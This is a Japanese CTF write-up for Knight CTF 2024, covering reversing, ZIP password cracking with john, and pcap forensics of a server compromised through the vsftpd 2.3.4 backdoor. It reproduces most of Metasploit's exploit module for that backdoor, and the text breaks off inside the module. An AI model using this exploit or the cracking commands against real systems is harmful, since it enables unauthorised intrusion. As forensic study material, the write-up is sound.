@@ -1,0 +1,497 @@
+<!DOCTYPE html><html lang="ja"><head><meta charset="utf-8"><meta name="viewport" content="width=device-width, initial-scale=1"><title>Knight CTF 2024 Writeup | かえるのひみつきち</title><meta name="description" content="Knight CTF 2024 Writeup"><link rel="canonical" href="https://kashiwaba-yuki.com/ctf-knight-ctf-2024/"><meta name="giscus:backlink" content="https://kashiwaba-yuki.com/ctf-knight-ctf-2024/"><link rel="icon" type="image/png" href="/icon.png"><link rel="apple-touch-icon" href="/icon.png"><link rel="alternate" type="application/rss+xml" title="かえるのひみつきち" href="/rss.xml"><meta property="og:title" content="Knight CTF 2024 Writeup | かえるのひみつきち"><meta property="og:description" content="Knight CTF 2024 Writeup"><meta property="og:site_name" content="かえるのひみつきち"><meta property="og:url" content="https://kashiwaba-yuki.com/ctf-knight-ctf-2024/"><meta property="og:image" content="https://kashiwaba-yuki.com/media/cards/ctf-knight-ctf-2024.png"><meta property="og:type" content="article"><script>
+      try {
+        if (localStorage.getItem('theme') === 'dark') document.documentElement.dataset.theme = 'dark';
+      } catch {}
+    </script><link rel="stylesheet" href="/_astro/_..DrhQLvix.css"><link rel="stylesheet" href="/_astro/Layout.GfBs9s8v.css"></head><body><a class="skip" href="#main">本文へ</a><header class="site-header" id="top"><div class="wrap topbar"><a href="/" class="brand" aria-label="かえるのひみつきち"><img class="site-icon" src="/icon.png" width="50" height="50" alt=""></a><nav id="navigation" aria-label="メイン"><a lang="en" href="/">Home</a><a lang="en" href="/tags/">Tags</a><a lang="en" href="/archive/">Archive</a><a lang="en" href="/about/">Profile</a></nav><div class="tools"><button class="search-opener" aria-label="記事を検索" aria-haspopup="dialog"><svg xmlns="http://www.w3.org/2000/svg" width="18" height="18" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="lucide lucide-search" aria-hidden="true"><path d="m21 21-4.34-4.34"></path><circle cx="11" cy="11" r="8"></circle></svg><span>記事を検索</span><kbd>/</kbd></button><a class="language" href="/tag/english/"><svg xmlns="http://www.w3.org/2000/svg" width="18" height="18" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="lucide lucide-globe" aria-hidden="true"><circle cx="12" cy="12" r="10"></circle><path d="M12 2a14.5 14.5 0 0 0 0 20 14.5 14.5 0 0 0 0-20"></path><path d="M2 12h20"></path></svg>English</a><button class="icon-button theme" aria-label="ダークモード"><svg xmlns="http://www.w3.org/2000/svg" width="21" height="21" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="lucide lucide-moon moon" aria-hidden="true"><path d="M20.985 12.486a9 9 0 1 1-9.473-9.472c.405-.022.617.46.402.803a6 6 0 0 0 8.268 8.268c.344-.215.825-.004.803.401"></path></svg><svg xmlns="http://www.w3.org/2000/svg" width="21" height="21" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="lucide lucide-sun sun" aria-hidden="true"><circle cx="12" cy="12" r="4"></circle><path d="M12 2v2"></path><path d="M12 20v2"></path><path d="m4.93 4.93 1.41 1.41"></path><path d="m17.66 17.66 1.41 1.41"></path><path d="M2 12h2"></path><path d="M20 12h2"></path><path d="m6.34 17.66-1.41 1.41"></path><path d="m19.07 4.93-1.41 1.41"></path></svg></button><button class="icon-button nav-toggle" aria-label="メニュー" aria-expanded="false" aria-controls="navigation"><svg xmlns="http://www.w3.org/2000/svg" width="23" height="23" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="lucide lucide-menu" aria-hidden="true"><path d="M4 5h16"></path><path d="M4 12h16"></path><path d="M4 19h16"></path></svg></button></div></div></header><main id="main"><article class="reading"><a class="back" href="/"><svg xmlns="http://www.w3.org/2000/svg" width="17" height="17" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="lucide lucide-arrow-left" aria-hidden="true"><path d="m12 19-7-7 7-7"></path><path d="M19 12H5"></path></svg> 記事一覧へ</a><header><h1>Knight CTF 2024 Writeup</h1><time datetime="2024-01-23T00:00:00.000Z"><svg xmlns="http://www.w3.org/2000/svg" width="16" height="16" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="lucide lucide-calendar-days" aria-hidden="true"><path d="M8 2v3"></path><path d="M16 2v3"></path><rect x="3" y="3" width="18" height="18" rx="2"></rect><path d="M3 9h18"></path><path d="M8 13h.01"></path><path d="M12 13h.01"></path><path d="M16 13h.01"></path><path d="M8 17h.01"></path><path d="M12 17h.01"></path><path d="M16 17h.01"></path></svg> 2024.01.23</time><div class="chips"><a href="/tag/rev/">Rev</a><a href="/tag/forensic/">Forensic</a></div></header><details class="toc" open><summary>もくじ</summary><a href="#もくじ">もくじ</a><a href="#dragons-binaryrev">Dragon&#39;s Binary(Rev)</a><a href="#knight-armouryrev">Knight Armoury(Rev)</a><a href="#flag-huntforensic">Flag Hunt!(Forensic)</a><a href="#networking">Networking</a><a class="nested" href="#vicker-ipforensic">Vicker IP(Forensic)</a><a class="nested" href="#basic-enumforensic">Basic Enum(Forensic)</a><a class="nested" href="#vulnerable-serviceforensic">Vulnerable Service(Forensic)</a><a class="nested" href="#portforensic">PORT(Forensic)</a><a class="nested" href="#cve-idforensic">CVE ID(Forensic)</a><a class="nested" href="#famous-toolforensic">Famous Tool(Forensic)</a><a class="nested" href="#hidden-fileforensic">Hidden File(Forensic)</a><a class="nested" href="#confidentialforensic">Confidential(Forensic)</a><a class="nested" href="#backdoorforensic">BackDoor(Forensic)</a><a class="nested" href="#backdoor-pathforensic">BackDoor Path(Forensic)</a><a class="nested" href="#super-adminforensic">Super Admin(Forensic)</a><a class="nested" href="#admin-flagforensic">Admin Flag(Forensic)</a><a class="nested" href="#vulnforensic">Vuln(Forensic)</a><a class="nested" href="#famous-tool-2forensic">Famous Tool 2(Forensic)</a><a class="nested" href="#something-interestingforensic">Something Interesting(Forensic)</a><a class="nested" href="#hidden-pageforensic">Hidden Page(Forensic)</a><a class="nested" href="#db-detailsforensic">DB Details(Forensic)</a><a class="nested" href="#api-keyforensic">API Key(Forensic)</a><a href="#digital-forensics">Digital Forensics</a><a class="nested" href="#osforensic">OS(Forensic)</a><a class="nested" href="#passwordforensic">Password(Forensic)</a><a class="nested" href="#ip-addrforensic">IP Addr(Forensic)</a><a class="nested" href="#noteforensic">Note(Forensic)</a><a class="nested" href="#executionforensic">Execution(Forensic)</a><a class="nested" href="#path-of-the-executableforensic">Path of the Executable(Forensic)</a><a class="nested" href="#maliciousforensic">Malicious(Forensic)</a><a href="#まとめ">まとめ</a></details><div class="prose"><p>Knight CTF 2024 に 0nePadding で参加していました。</p>
+<p>時間的な問題もありあまり解けませんでしたが、最終順位は 68 位でした。</p>
+<p><img src="/media/2024-01-21-ctf-kight-ctf-2024/image-20240123141643921.png" alt="image-20240123141643921"></p>
+<p>珍しく Forensic もりもりな CTF で楽しく参加できました。</p>
+<!-- omit in toc -->
+<h2 id="もくじ">もくじ</h2>
+<ul>
+<li><a href="#dragons-binaryrev">Dragon's Binary(Rev)</a></li>
+<li><a href="#knight-armouryrev">Knight Armoury(Rev)</a></li>
+<li><a href="#flag-huntforensic">Flag Hunt!(Forensic)</a></li>
+<li><a href="#networking">Networking</a>
+<ul>
+<li><a href="#vicker-ipforensic">Vicker IP(Forensic)</a></li>
+<li><a href="#basic-enumforensic">Basic Enum(Forensic)</a></li>
+<li><a href="#vulnerable-serviceforensic">Vulnerable Service(Forensic)</a></li>
+<li><a href="#portforensic">PORT(Forensic)</a></li>
+<li><a href="#cve-idforensic">CVE ID(Forensic)</a></li>
+<li><a href="#famous-toolforensic">Famous Tool(Forensic)</a></li>
+<li><a href="#hidden-fileforensic">Hidden File(Forensic)</a></li>
+<li><a href="#confidentialforensic">Confidential(Forensic)</a></li>
+<li><a href="#backdoorforensic">BackDoor(Forensic)</a></li>
+<li><a href="#backdoor-pathforensic">BackDoor Path(Forensic)</a></li>
+<li><a href="#super-adminforensic">Super Admin(Forensic)</a></li>
+<li><a href="#admin-flagforensic">Admin Flag(Forensic)</a></li>
+<li><a href="#vulnforensic">Vuln(Forensic)</a></li>
+<li><a href="#famous-tool-2forensic">Famous Tool 2(Forensic)</a></li>
+<li><a href="#something-interestingforensic">Something Interesting(Forensic)</a></li>
+<li><a href="#hidden-pageforensic">Hidden Page(Forensic)</a></li>
+<li><a href="#db-detailsforensic">DB Details(Forensic)</a></li>
+<li><a href="#api-keyforensic">API Key(Forensic)</a></li>
+</ul>
+</li>
+<li><a href="#digital-forensics">Digital Forensics</a>
+<ul>
+<li><a href="#osforensic">OS(Forensic)</a></li>
+<li><a href="#passwordforensic">Password(Forensic)</a></li>
+<li><a href="#ip-addrforensic">IP Addr(Forensic)</a></li>
+<li><a href="#noteforensic">Note(Forensic)</a></li>
+<li><a href="#executionforensic">Execution(Forensic)</a></li>
+<li><a href="#path-of-the-executableforensic">Path of the Executable(Forensic)</a></li>
+<li><a href="#maliciousforensic">Malicious(Forensic)</a></li>
+</ul>
+</li>
+<li><a href="#%E3%81%BE%E3%81%A8%E3%82%81">まとめ</a></li>
+</ul>
+<h2 id="dragons-binaryrev">Dragon's Binary(Rev)</h2>
+<blockquote>
+<p>In the mystical land of Eldoria, a fierce dragon had captured the kingdom's most precious treasure, hiding it behind a magical binary. The bravest knight of the realm, Sir Emeric, known for both sword and wit, embarked on a quest to retrieve the treasure. To succeed, he must reverse the dragon's binary. As Sir Emeric's trusted apprentice in "Dragon's Binary" you are tasked with solving the cipher to reveal the hidden treasure and help vanquish the dragon's spell. Your journey is filled with mystery and danger, where only the sharpest mind can prevail.</p>
+</blockquote>
+<p>問題バイナリとして与えられたファイルを Ghidra で解析すると、標準入力から受け取ったパスワードを検証していることがわかります。</p>
+<p><img src="/media/2024-01-21-ctf-kight-ctf-2024/image-20240121114105370.png" alt="image-20240121114105370"></p>
+<p>この検証は、ハードコードされた文字列(letMeIn)と IamDragon を XOR したものを、入力値を XOR したものと比較していることがわかります。</p>
+<p>正しい Flag は <code>KCTF{letMeIn}</code> でした。</p>
+<h2 id="knight-armouryrev">Knight Armoury(Rev)</h2>
+<blockquote>
+<p>In a realm where magic and technology merge, lies the Knight Armoury, home to the legendary "Sword of Bytes." Forged by Knight Squad, this digital sword holds immense power. Your mission: reverse the ancient binary guarding the Armoury and claim the sword to become the protector of the digital kingdom. Only the wisest and most skilled in reverse engineering can succeed. Are you ready to embark on this epic journey?</p>
+</blockquote>
+<p>問題バイナリを Ghidra で解析するとパスワードがすぐにわかりました。</p>
+<p>これをサーバに送り込むと Flag を取得できました。</p>
+<p><img src="/media/2024-01-21-ctf-kight-ctf-2024/image-20240121122032392.png" alt="image-20240121122032392"></p>
+<h2 id="flag-huntforensic">Flag Hunt!(Forensic)</h2>
+<blockquote>
+<p>Hunt your way through the challenge and Capture The hidden Flag!!!</p>
+</blockquote>
+<p>問題バイナリとして与えられた暗号化 ZIP ファイルを john でハッシュクラックすると解凍用のパスワードを特定できます。</p>
+<pre class="astro-code" data-language="bash" tabindex="0"><code class="language-bash"><span style="color:var(--astro-code-token-function)">zip2john</span> <span style="color:var(--astro-code-token-string)">chall.zip</span> <span style="color:var(--astro-code-token-keyword)">&gt;</span> <span style="color:var(--astro-code-token-string)">hash.txt</span>
+
+<span style="color:var(--astro-code-token-comment)"># 辞書を使用して解析</span>
+<span style="color:var(--astro-code-token-function)">john</span> <span style="color:var(--astro-code-token-string)">--wordlist=/usr/share/wordlists/rockyou.txt</span> <span style="color:var(--astro-code-token-string)">hash.txt</span>
+</code></pre>
+<p><img src="/media/2024-01-21-ctf-kight-ctf-2024/image-20240121124006712.png" alt="image-20240121124006712"></p>
+<p>ファイルを展開すると、大量の画像ファイルと、key.wav というファイルが見つかりました。</p>
+<p><img src="/media/2024-01-21-ctf-kight-ctf-2024/image-20240121124113761.png" alt="image-20240121124113761"></p>
+<p>画像ファイルについては md5 ハッシュで比較すると、1 つだけ異なる Hash 値を持つファイルが見つかります。</p>
+<p><img src="/media/2024-01-21-ctf-kight-ctf-2024/image-20240121124442840.png" alt="image-20240121124442840"></p>
+<p>また、key.wav を解析ツールにぶち込んでモールス信号をデコードすると、<code>morsecodetotherescue!!</code> というパスフレーズを特定できます。</p>
+<p>参考：<a href="https://morsecode.world/international/decoder/audio-decoder-adaptive.html">Morse Code Adaptive Audio Decoder | Morse Code World</a></p>
+<p>あとはこのパスフレーズを使用して img725.jpg に対して steghide extract を実行すると Flag を取得できます。</p>
+<h2 id="networking">Networking</h2>
+<h3 id="vicker-ipforensic">Vicker IP(Forensic)</h3>
+<blockquote>
+<p>Hi! It's good to see you again in my networking series. There are total 18 challenges in this series &amp; based on real life events of how can a server be compromised. Please download the attachment which will be used to answer all the questions. Don't make it too complex. Just keep it simple. Hope you'll solve them all. Wish you all a very good luck.</p>
+<p>Scenario: Recently one of Knight Squad's asset was compromised. We've figured out most but need your help to investigate the case deeply. As a SOC analyst, analyze the pacp file &amp; identify the issues.</p>
+<p>So let's start with the basic.</p>
+<p>What is the victim &amp; attacker ip?</p>
+</blockquote>
+<p>問題バイナリとして与えられた pcap ファイルを解析していく一連の問題です。</p>
+<p>最初の問題では、Victim と Attacker の IP アドレスを特定する必要があります。</p>
+<p>適当に攻撃クエリっぽい URL をリクエストしているパケットを特定することで Attacker と Victim を特定できます。</p>
+<p><img src="/media/2024-01-21-ctf-kight-ctf-2024/image-20240121183054187.png" alt="image-20240121183054187"></p>
+<p>このパケットを見てみると Web スキャンのような攻撃を仕掛けていることがわかります。</p>
+<p><img src="/media/2024-01-21-ctf-kight-ctf-2024/image-20240121183137392.png" alt="image-20240121183137392"></p>
+<p>というわけで、正しい Flag は <code>KCTF{192.168.1.8_192.168.1.7}</code> になりました。</p>
+<h3 id="basic-enumforensic">Basic Enum(Forensic)</h3>
+<blockquote>
+<p>What tool did the attacker use to do basic enumeration of the server?</p>
+<p>Please use the attachment of the first challenge.</p>
+<p>Flag Format: KCTF{toolname}</p>
+</blockquote>
+<p>次の問題では、Web スキャンを仕掛けているツールを特定する必要があります。</p>
+<p><img src="/media/2024-01-21-ctf-kight-ctf-2024/image-20240121185400349.png" alt="image-20240121185400349"></p>
+<p>アクセス履歴を見ると、Nikto という文字の入ったファイルにアクセスしている状況を確認できました。</p>
+<p><img src="/media/2024-01-21-ctf-kight-ctf-2024/image-20240121190832240.png" alt="image-20240121190832240"></p>
+<p>そのため、<code>KCTF{nikto}</code> が正しい Flag になりました。</p>
+<h3 id="vulnerable-serviceforensic">Vulnerable Service(Forensic)</h3>
+<blockquote>
+<p>What service was vulnerable to the main server?</p>
+<p>Please use the attachment of the first challenge.</p>
+<p>Flag Format: KCTF{service_version} &gt;&gt;all_lower_case</p>
+</blockquote>
+<p>次に Flag となる情報は、Attacker が悪用した脆弱性を持つサービスとそのバージョンのようです。</p>
+<p>一通り攻撃パケットを見ていくと、Attacker が FTP を使用して足掛かりを取得していることがわかります。</p>
+<p>FTP のパケットを順に見ていくと、以下のような不自然なパケットが見つかります。</p>
+<p><img src="/media/2024-01-21-ctf-kight-ctf-2024/image-20240122215826994.png" alt="image-20240122215826994"></p>
+<p>これは、vsFTPd 2.3.4 に埋め込まれたバックドアを悪用したもので、<code>:)</code> を含むユーザ名で FTP 接続を試みた際に TCP 6200 ポートのバックドアを起動する脆弱性です。</p>
+<blockquote>
+<p>vsftpdのバージョン2.3.4のソースファイル「vsftpd-2.3.4.tar.gz」にリモートから任意のコードの実行を可能にするバックドアコードが含まれていました。
+バックドアコードを含んだ状態でvsftpdをインストールおよび起動すると、特定の文字列「:)」を含むユーザー名でFTP接続した際にバックドアポートであるTCP6200番がオープンします。バックドアポートにリモートから接続すると任意のコマンドが実行可能となります。</p>
+</blockquote>
+<p>参考：<a href="https://www.intellilink.co.jp/column/vulner/2011/070600.aspx">vsftpd 2.3.4に含まれたバックドアに関する検証レポート | NTTデータ先端技術株式会社</a></p>
+<p>そこで、正しい Flag は <code>KCTF{vsftpd_2.3.4}</code> となります。(Lower Case にする必要がある点を見落としていて Flag を通すことができませんでした。。)</p>
+<h3 id="portforensic">PORT(Forensic)</h3>
+<blockquote>
+<p>What was the port number of the reverse shell of the server?</p>
+<p>Please use the attachment of the first challenge.</p>
+<p>Flag Format: KCTF{port}</p>
+</blockquote>
+<p>次の問題は、Attacker がリバースシェルを取得したポートが Flag になります。</p>
+<p>これは先ほど特定した脆弱性の情報を調べれば 6200 であることがわかります。</p>
+<p>WireShark で見てみると、どうやら root ユーザのシェルを取得しているようです。</p>
+<p><img src="/media/2024-01-21-ctf-kight-ctf-2024/image-20240122220256038.png" alt="image-20240122220256038"></p>
+<p>正しい Flag は <code>KCTF{6200}</code> になります。</p>
+<h3 id="cve-idforensic">CVE ID(Forensic)</h3>
+<blockquote>
+<p>What's the CVE id for the vulnerable service?</p>
+<p>Please use the attachment of the first challenge.</p>
+</blockquote>
+<p>これも脆弱性について調べた情報を元に正しい Flag が <code>KCTF{CVE-2011-2523}</code> であることを特定できます。</p>
+<p>参考：<a href="https://www.exploit-db.com/exploits/49757">vsftpd 2.3.4 - Backdoor Command Execution - Unix remote Exploit</a></p>
+<h3 id="famous-toolforensic">Famous Tool(Forensic)</h3>
+<blockquote>
+<p>The attacker used a popular tool to gain access of the server. Can you name it?</p>
+</blockquote>
+<p>Attacker がサーバへのアクセスを取得した有名ツールを特定せよという問題です。</p>
+<p>とりあえず脆弱性がわかっているので、<code>vsftpd 2.3.4 backdoor tool</code> などで検索してみると上位が大体 Metasploit でした。</p>
+<p><img src="/media/2024-01-21-ctf-kight-ctf-2024/image-20240122221711629.png" alt="image-20240122221711629"></p>
+<p>このまま <code>KCTF{metasploit}</code> を試しても正解できますが、せっかくなので中身を見ていきます。</p>
+<pre class="astro-code" data-language="c" tabindex="0"><code class="language-c">##
+# $Id: vsftpd_234_backdoor.rb <span style="color:var(--astro-code-token-constant)">13099</span> <span style="color:var(--astro-code-token-constant)">2011</span><span style="color:var(--astro-code-token-keyword)">-0</span><span style="color:var(--astro-code-token-constant)">7</span><span style="color:var(--astro-code-token-keyword)">-0</span><span style="color:var(--astro-code-token-constant)">5</span> <span style="color:var(--astro-code-token-keyword)">0</span><span style="color:var(--astro-code-token-constant)">5</span>:<span style="color:var(--astro-code-token-constant)">20</span>:47Z hdm $
+##
+
+##
+# This file is part of the Metasploit Framework and may be subject to
+# redistribution and commercial restrictions. Please see the Metasploit
+# Framework web site <span style="color:var(--astro-code-token-keyword)">for</span> more information on licensing and terms of use.
+# http:<span style="color:var(--astro-code-token-comment)">//metasploit.com/framework/</span>
+##
+
+require <span style="color:var(--astro-code-token-string-expression)">'msf/core'</span>
+
+class Metasploit3 <span style="color:var(--astro-code-token-keyword)">&lt;</span> Msf::Exploit::Remote
+	Rank <span style="color:var(--astro-code-token-keyword)">=</span> ExcellentRanking
+
+	include Msf::Exploit::Remote::Tcp
+
+	def <span style="color:var(--astro-code-token-function)">initialize</span>(info <span style="color:var(--astro-code-token-keyword)">=</span> {})
+		<span style="color:var(--astro-code-token-function)">super</span>(<span style="color:var(--astro-code-token-function)">update_info</span>(info<span style="color:var(--astro-code-token-punctuation)">,</span>
+			<span style="color:var(--astro-code-token-string-expression)">'Name'</span>           <span style="color:var(--astro-code-token-keyword)">=&gt;</span> <span style="color:var(--astro-code-token-string-expression)">'VSFTPD v2.3.4 Backdoor Command Execution'</span><span style="color:var(--astro-code-token-punctuation)">,</span>
+			<span style="color:var(--astro-code-token-string-expression)">'Description'</span>    <span style="color:var(--astro-code-token-keyword)">=&gt;</span> <span style="color:var(--astro-code-token-keyword)">%</span>q{
+					This module exploits a malicious backdoor that was added to the	VSFTPD download
+					<span style="color:var(--astro-code-token-constant)">archive</span><span style="color:var(--astro-code-token-punctuation)">.</span> This backdoor was introdcued into the vsftpd<span style="color:var(--astro-code-token-keyword)">-</span>2.3.4.tar.gz archive between
+					June 30th <span style="color:var(--astro-code-token-constant)">2011</span> and July 1st <span style="color:var(--astro-code-token-constant)">2011</span> according to the most recent information
+					<span style="color:var(--astro-code-token-constant)">available</span><span style="color:var(--astro-code-token-punctuation)">.</span> This backdoor was removed on July 3rd <span style="color:var(--astro-code-token-constant)">2011.</span>
+			}<span style="color:var(--astro-code-token-punctuation)">,</span>
+			<span style="color:var(--astro-code-token-string-expression)">'Author'</span>         <span style="color:var(--astro-code-token-keyword)">=&gt;</span> [ <span style="color:var(--astro-code-token-string-expression)">'hdm'</span><span style="color:var(--astro-code-token-punctuation)">,</span> <span style="color:var(--astro-code-token-string-expression)">'mc'</span> ]<span style="color:var(--astro-code-token-punctuation)">,</span>
+			<span style="color:var(--astro-code-token-string-expression)">'License'</span>        <span style="color:var(--astro-code-token-keyword)">=&gt;</span> MSF_LICENSE<span style="color:var(--astro-code-token-punctuation)">,</span>
+			<span style="color:var(--astro-code-token-string-expression)">'Version'</span>        <span style="color:var(--astro-code-token-keyword)">=&gt;</span> <span style="color:var(--astro-code-token-string-expression)">'$Revision: 13099 $'</span><span style="color:var(--astro-code-token-punctuation)">,</span>
+			<span style="color:var(--astro-code-token-string-expression)">'References'</span>     <span style="color:var(--astro-code-token-keyword)">=&gt;</span>
+				[
+					[ <span style="color:var(--astro-code-token-string-expression)">'URL'</span><span style="color:var(--astro-code-token-punctuation)">,</span> <span style="color:var(--astro-code-token-string-expression)">'http://pastebin.com/AetT9sS5'</span>]<span style="color:var(--astro-code-token-punctuation)">,</span>
+					[ <span style="color:var(--astro-code-token-string-expression)">'URL'</span><span style="color:var(--astro-code-token-punctuation)">,</span> <span style="color:var(--astro-code-token-string-expression)">'http://scarybeastsecurity.blogspot.com/2011/07/alert-vsftpd-download-backdoored.html'</span> ]<span style="color:var(--astro-code-token-punctuation)">,</span>
+				]<span style="color:var(--astro-code-token-punctuation)">,</span>
+			<span style="color:var(--astro-code-token-string-expression)">'Privileged'</span>     <span style="color:var(--astro-code-token-keyword)">=&gt;</span> true<span style="color:var(--astro-code-token-punctuation)">,</span>
+			<span style="color:var(--astro-code-token-string-expression)">'Platform'</span>       <span style="color:var(--astro-code-token-keyword)">=&gt;</span> [ <span style="color:var(--astro-code-token-string-expression)">'unix'</span> ]<span style="color:var(--astro-code-token-punctuation)">,</span>
+			<span style="color:var(--astro-code-token-string-expression)">'Arch'</span>           <span style="color:var(--astro-code-token-keyword)">=&gt;</span> ARCH_CMD<span style="color:var(--astro-code-token-punctuation)">,</span>
+			<span style="color:var(--astro-code-token-string-expression)">'Payload'</span>        <span style="color:var(--astro-code-token-keyword)">=&gt;</span>
+				{
+					<span style="color:var(--astro-code-token-string-expression)">'Space'</span>    <span style="color:var(--astro-code-token-keyword)">=&gt;</span> <span style="color:var(--astro-code-token-constant)">2000</span><span style="color:var(--astro-code-token-punctuation)">,</span>
+					<span style="color:var(--astro-code-token-string-expression)">'BadChars'</span> <span style="color:var(--astro-code-token-keyword)">=&gt;</span> <span style="color:var(--astro-code-token-string-expression)">''</span><span style="color:var(--astro-code-token-punctuation)">,</span>
+					<span style="color:var(--astro-code-token-string-expression)">'DisableNops'</span> <span style="color:var(--astro-code-token-keyword)">=&gt;</span> <span style="color:var(--astro-code-token-constant)">true</span><span style="color:var(--astro-code-token-punctuation)">,</span>
+					<span style="color:var(--astro-code-token-string-expression)">'Compat'</span>      <span style="color:var(--astro-code-token-keyword)">=&gt;</span>
+						{
+							<span style="color:var(--astro-code-token-string-expression)">'PayloadType'</span>    <span style="color:var(--astro-code-token-keyword)">=&gt;</span> <span style="color:var(--astro-code-token-string-expression)">'cmd_interact'</span><span style="color:var(--astro-code-token-punctuation)">,</span>
+							<span style="color:var(--astro-code-token-string-expression)">'ConnectionType'</span> <span style="color:var(--astro-code-token-keyword)">=&gt;</span> <span style="color:var(--astro-code-token-string-expression)">'find'</span>
+						}
+				}<span style="color:var(--astro-code-token-punctuation)">,</span>
+			<span style="color:var(--astro-code-token-string-expression)">'Targets'</span>        <span style="color:var(--astro-code-token-keyword)">=&gt;</span>
+				[
+					[ <span style="color:var(--astro-code-token-string-expression)">'Automatic'</span><span style="color:var(--astro-code-token-punctuation)">,</span> { } ]<span style="color:var(--astro-code-token-punctuation)">,</span>
+				]<span style="color:var(--astro-code-token-punctuation)">,</span>
+			<span style="color:var(--astro-code-token-string-expression)">'DisclosureDate'</span> <span style="color:var(--astro-code-token-keyword)">=&gt;</span> <span style="color:var(--astro-code-token-string-expression)">'Jul 3 2011'</span><span style="color:var(--astro-code-token-punctuation)">,</span>
+			<span style="color:var(--astro-code-token-string-expression)">'DefaultTarget'</span> <span style="color:var(--astro-code-token-keyword)">=&gt;</span> <span style="color:var(--astro-code-token-constant)">0</span>))
+
+		<span style="color:var(--astro-code-token-function)">register_options</span>([ <span style="color:var(--astro-code-token-function)">Opt::RPORT</span>(<span style="color:var(--astro-code-token-constant)">21</span>) ]<span style="color:var(--astro-code-token-punctuation)">,</span> self.class)
+	end
+
+	def exploit
+
+		nsock <span style="color:var(--astro-code-token-keyword)">=</span> self.<span style="color:var(--astro-code-token-function)">connect</span>(<span style="color:var(--astro-code-token-constant)">false</span><span style="color:var(--astro-code-token-punctuation)">,</span> {<span style="color:var(--astro-code-token-string-expression)">'RPORT'</span> <span style="color:var(--astro-code-token-keyword)">=&gt;</span> <span style="color:var(--astro-code-token-constant)">6200</span>}) rescue nil
+		<span style="color:var(--astro-code-token-keyword)">if</span> nsock
+			<span style="color:var(--astro-code-token-function)">print_status</span>(<span style="color:var(--astro-code-token-string-expression)">"The port used by the backdoor bind listener is already open"</span>)
+			<span style="color:var(--astro-code-token-function)">handle_backdoor</span>(nsock)
+			<span style="color:var(--astro-code-token-keyword)">return</span>
+		end
+
+		# Connect to the FTP service port first
+		connect
+
+		banner <span style="color:var(--astro-code-token-keyword)">=</span> sock.<span style="color:var(--astro-code-token-function)">get_once</span>(<span style="color:var(--astro-code-token-keyword)">-</span><span style="color:var(--astro-code-token-constant)">1</span><span style="color:var(--astro-code-token-punctuation)">,</span> <span style="color:var(--astro-code-token-constant)">30</span>).to_s
+		<span style="color:var(--astro-code-token-function)">print_status</span>(<span style="color:var(--astro-code-token-string-expression)">"Banner: #{banner.strip}"</span>)
+
+		sock.<span style="color:var(--astro-code-token-function)">put</span>(<span style="color:var(--astro-code-token-string-expression)">"USER #{rand_text_alphanumeric(rand(6)+1)}:)\r\n"</span>)
+		resp <span style="color:var(--astro-code-token-keyword)">=</span> sock.<span style="color:var(--astro-code-token-function)">get_once</span>(<span style="color:var(--astro-code-token-keyword)">-</span><span style="color:var(--astro-code-token-constant)">1</span><span style="color:var(--astro-code-token-punctuation)">,</span> <span style="color:var(--astro-code-token-constant)">30</span>).to_s
+		<span style="color:var(--astro-code-token-function)">print_status</span>(<span style="color:var(--astro-code-token-string-expression)">"USER: #{resp.strip}"</span>)
+
+		<span style="color:var(--astro-code-token-keyword)">if</span> resp <span style="color:var(--astro-code-token-keyword)">=~</span> <span style="color:var(--astro-code-token-keyword)">/^</span><span style="color:var(--astro-code-token-constant)">530</span> <span style="color:var(--astro-code-token-keyword)">/</span>
+			<span style="color:var(--astro-code-token-function)">print_error</span>(<span style="color:var(--astro-code-token-string-expression)">"This server is configured for anonymous only and the backdoor code cannot be reached"</span>)
+			disconnect
+			<span style="color:var(--astro-code-token-keyword)">return</span>
+		end
+
+		<span style="color:var(--astro-code-token-keyword)">if</span> resp <span style="color:var(--astro-code-token-keyword)">!~</span> <span style="color:var(--astro-code-token-keyword)">/^</span><span style="color:var(--astro-code-token-constant)">331</span> <span style="color:var(--astro-code-token-keyword)">/</span>
+			<span style="color:var(--astro-code-token-function)">print_error</span>(<span style="color:var(--astro-code-token-string-expression)">"This server did not respond as expected: #{resp.strip}"</span>)
+			disconnect
+			<span style="color:var(--astro-code-token-keyword)">return</span>
+		end
+
+		sock.<span style="color:var(--astro-code-token-function)">put</span>(<span style="color:var(--astro-code-token-string-expression)">"PASS #{rand_text_alphanumeric(rand(6)+1)}\r\n"</span>)
+
+		# Do not bother reading the response from password<span style="color:var(--astro-code-token-punctuation)">,</span> just try the backdoor
+		nsock <span style="color:var(--astro-code-token-keyword)">=</span> self.<span style="color:var(--astro-code-token-function)">connect</span>(<span style="color:var(--astro-code-token-constant)">false</span><span style="color:var(--astro-code-token-punctuation)">,</span> {<span style="color:var(--astro-code-token-string-expression)">'RPORT'</span> <span style="color:var(--astro-code-token-keyword)">=&gt;</span> <span style="color:var(--astro-code-token-constant)">6200</span>}) rescue nil
+		<span style="color:var(--astro-code-token-keyword)">if</span> nsock
+			<span style="color:var(--astro-code-token-function)">print_good</span>(<span style="color:var(--astro-code-token-string-expression)">"Backdoor service has been spawned, handling..."</span>)
+			<span style="color:var(--astro-code-token-function)">handle_backdoor</span>(nsock)
+			<span style="color:var(--astro-code-token-keyword)">return</span>
+		end
+
+		disconnect
+
+	end
+
+	def <span style="color:var(--astro-code-token-function)">handle_backdoor</span>(s)
+
+		s.<span style="color:var(--astro-code-token-function)">put</span>(<span style="color:var(--astro-code-token-string-expression)">"id\n"</span>)
+
+		r <span style="color:var(--astro-code-token-keyword)">=</span> s.<span style="color:var(--astro-code-token-function)">get_once</span>(<span style="color:var(--astro-code-token-keyword)">-</span><span style="color:var(--astro-code-token-constant)">1</span><span style="color:var(--astro-code-token-punctuation)">,</span> <span style="color:var(--astro-code-token-constant)">5</span>).to_s
